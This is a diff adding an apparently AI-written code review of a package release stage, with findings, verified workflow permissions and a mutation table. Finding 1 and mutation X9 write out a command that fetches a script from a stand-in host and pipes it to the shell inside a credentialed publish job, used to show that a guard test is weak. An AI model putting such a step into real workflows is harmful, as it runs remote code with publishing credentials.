@@ -3023,3 +3023,47 @@ in the gate.
 Not done in S3 (carried, unchanged from the plan): `fix/kernel-group-pins`,
 the final-report capabilities pin, the `ECONNREFUSED` flake task; «Not yet»
 items in the README. S4 not started.
+
+## Review — S3
+
+*— claude-opus-5-5, 2026-12-27 — fresh context, SAME model as the executor (shared blind spots possible; S3a is load-bearing, so a different-model pass is still advisable).*
+
+**VERDICT: REQUEST-CHANGES** (one finding, small; everything else holds).
+
+**Gate (re-run):** `bun run check` → `30977 pass · 29 skip · 0 fail`, 2181 files, typecheck clean, lint 0/0 — matches Execution.
+
+**Findings**
+
+1. **The publish-job guard does not prove its property** (`scripts/test/devkit-release-workflow.test.ts:91-94`). It claims «only the sha check and npm publish», but each `run:` is matched by `/sha256sum -c|npm publish|npm --version|node --version/` as a SUBSTRING. Mutation: a step `curl -s https://example.invalid/x.sh | sh; npm --version` added to `publish` (the only job holding `id-token: write`) → the suite stays **9 pass / 0 fail**. Nor is the sha check asserted to come BEFORE `npm publish`. Fix: match each `publish` step's `run` exactly against the three committed commands (whole-string allowlist), and assert the order `download-artifact → sha256sum -c → npm publish`. The workflow file itself is correct today; the test is what must hold it.
+2. *(nit)* `RunQueue.fail` (`packages/kernel/src/devkit/run.ts`, `fail()`) rejects a pending reader AND keeps `failure`, so the next `next()` throws the same error again (repro `.tentacle/tmp/devkit-s3-review/q/q.ts`: `0 rejected TypeError: boom`, `1 rejected TypeError: boom`); the comment says «thrown once». Clear `failure` when a failer consumed it.
+3. *(nit)* `devkit.yml` path filter omits the root `package.json` (the `devkit:*` scripts), `LICENSE`/`NOTICE` (shipped) and `tsconfig.json`; a change there does not run the consumer CI.
+4. *(nit)* The shipped `dist/*.js` keep tentacle's internal comments (139 `docs/feat|fix` references, test-file citations). No secret or personal data (grep below), just noise; `removeComments` for `.js` (keeping `.d.ts` JSDoc) is an option.
+5. *(nit)* An `approve` that never settles after a `break` keeps `result` pending (the abort does not reach a pending `approve`); worth one README line.
+
+**What holds (verified, not taken from Execution)**
+
+- **Plan match:** S3a/S3b as in «Implementation — S3» + revision 1; drifts 1–11 are justified. Drift 1 (`providers/test/web-runtime.test.ts`) only widens the resolver (now also follows `@tentacle/<pkg>/<sub>`), no assertion changed — accepted.
+- **Public `.d.ts`:** `api/devkit.api.d.ts` = `index`, `zod`, `errors`, `devkit/{errors,model,run,tool,types}`; the only external import `zod/v4/core`; no `loop`/`executor`/provider/`RoundInput`/`LoopHooks` type. Exports map: `.`, `./zod`, `./package.json`.
+- **Tentacle unchanged:** `git diff 1916a3e05..HEAD` touches no test under `agent|core|daemon|cli|tui` (single-broker test untouched), no golden; only the 7 importers' specifier. **The loop moved** (`loop.ts` `runTools` throw, `executor.ts` required `authorize` + `runPrepared` catch): no added await on tentacle's path, but per the behaviour-preservation rule **the harness bench vs `main` is REQUIRED before merge** (still open in Execution).
+- **S3 debt closed:** `runTools` absent → throws; `authorize` required (`authorizeOf` gone); `allowAll` → `authorizeAll` + grep guard; `runPrepared` catch (group path, R7); `validate` in `try`; `withResolvers` gone (W5 compile guard); eager run + `return()` abort; `usage` forwarded; `stopOf` maps `max_token_budget` (test). Carried items as listed.
+- **Pack:** rebuilt here; `devkit:pack OK — 72 files, 337699 B`, shasum `cc9a3328…` = Execution's (reproducible). No `src/`, `test/`, `internal.*`, non-`.d.ts` `.ts`; grep for keys / private IPs / home paths in `dist` + README: only public URLs (api.anthropic.com, the already-public GitHub repo).
+- **Release workflow:** `permissions: {}`; `id-token` only in `publish` (no checkout/install, sha-checked tarball, `--ignore-scripts`); `contents: write` only in `release`; tag-only trigger, main-ancestry check, `persist-credentials: false`, all actions SHA-pinned, no `secrets.`. Residuals as stated (environment enforcement UNVERIFIED; tag ruleset = owner step 0).
+- **Journey actually runs** (installed TARBALL, copy of `consumer/` in `.tentacle/tmp/devkit-s3-review/`): `devkit journey OK` on node v20.20.2, v25.0.0, bun 1.4.5, workerd (miniflare); `tsc` node16 + bundler rc 0. GitHub CI runs still unrun (no push), as Execution says.
+
+**Mutations (each red, reverted; `git status` clean after)**
+
+| # | Mutation | Result |
+|---|---|---|
+| X1 | `approve` answer truthy instead of `=== true` | devkit-run case 5 `{ deny }` red |
+| X2 | `result.messages` keeps the `system` option message | round-trip red, both APIs |
+| X3 | a public type referencing `../model.ts` | api-report 2 (`+ model.d.ts`) + 3 red |
+| X4 | `workflow_dispatch` added to the release trigger | trigger test red |
+| X5 | sha check removed from `publish` | publish test red |
+| X6 | `dependencies` in the manifest | manifest test red |
+| X7 | installed dist: `tool_result` events dropped | consumer journey FAILED (c), both APIs |
+| X8 | installed manifest: `"./dist/*"` exported | consumer journey FAILED (deep import resolved) |
+| X9 | arbitrary `curl … \| sh; npm --version` step in `publish` | **green — finding 1** |
+
+**Attacks tried:** a hidden command in the OIDC job (found 1); error re-delivery from the run queue (nit 2); leaking an internal type through the façade (caught); a deep import into `dist/` (caught by the consumer); tarball contents/secret grep (clean); goldens/broker drift (none).
+
+**Executor behaviour:** faithful to the plan, drifts declared with reasons, honest about what was not run (CI, bench, live). One test weaker than its title claims.
